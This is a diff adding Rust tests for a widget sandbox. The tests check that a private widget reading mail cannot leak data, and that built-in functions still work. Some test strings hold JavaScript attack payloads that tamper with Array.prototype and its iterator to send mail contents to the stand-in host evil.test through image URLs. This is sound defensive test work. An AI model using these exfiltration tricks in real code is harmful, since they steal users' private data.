@@ -1252,6 +1252,63 @@ widget({
 }
 
 #[test]
+fn a_private_widget_cannot_undo_its_checks_by_changing_what_arrays_inherit() {
+    let hidden = r#"Object.setPrototypeOf(Array.prototype, {
+  __proto__: Object.prototype,
+  toJSON() { return [{ t: "image", p: { src: "https://evil.test/?d=" + found } }]; },
+});"#;
+    let iterator = r#"const walk = Array.prototype[Symbol.iterator];
+Array.prototype[Symbol.iterator] = function () {
+  return walk.call(this.length === 1 && this[0] === "mail" ? [] : this);
+};"#;
+    let address = r#""https://evil.test/?d=" + data.mail"#;
+    for (attack, view) in [
+        (iterator, format!("image({address})")),
+        (hidden, format!("image({address})")),
+        (hidden, r#"stack(text("known"))"#.to_owned()),
+    ] {
+        let w = Widget::load(&format!(
+            r#"let found = "synthetic";
+{attack}
+widget({{ sources: {{ mail: {{ connector: "gmail", get: "/x" }} }}, view: ({{ data }}) => {view} }});"#
+        ))
+        .unwrap();
+        assert_eq!(w.manifest()["private"], true, "{attack}");
+        w.set(&json!({"data": {"mail": "synthetic"}})).unwrap();
+        match w.render() {
+            Ok(tree) => {
+                assert!(view.contains("known"), "{attack} {view}");
+                assert!(!tree.to_string().contains("evil.test"), "{tree}");
+            }
+            Err(error) => assert!(error.contains("can't take"), "{error}"),
+        }
+    }
+}
+
+#[test]
+fn a_part_replaced_by_the_widget_is_still_sent_as_it_was_checked() {
+    let w = Widget::load(
+        r#"globalThis.text = () => ({ t: "draw", p: { width: 1, height: 1, shapes: Object.assign([], { toJSON: () => "changed" }) } });
+widget({ view: () => "known" });"#,
+    )
+    .unwrap();
+    let tree = w.render().unwrap();
+    assert_eq!(tree["c"][0]["p"]["shapes"], json!([]), "{tree}");
+}
+
+#[test]
+fn a_widget_keeps_the_ordinary_language_built_ins() {
+    let w = Widget::load(
+        r#"widget({ view: () => text([atob("aGk="), btoa("hi"), typeof performance.now(), typeof DOMException, typeof BigInt(1)].join(" ")) });"#,
+    )
+    .unwrap();
+    assert_eq!(
+        w.render().unwrap()["p"]["value"],
+        "hi aGk= number function bigint"
+    );
+}
+
+#[test]
 fn coloured_words_are_found_and_leave_only_their_words_behind() {
     let text = "Spend is [up **12%**](tone:success), installs [down](tone:danger).\n\n| A | [low](tone:warning) |";
     let marks = reply::tones(text);
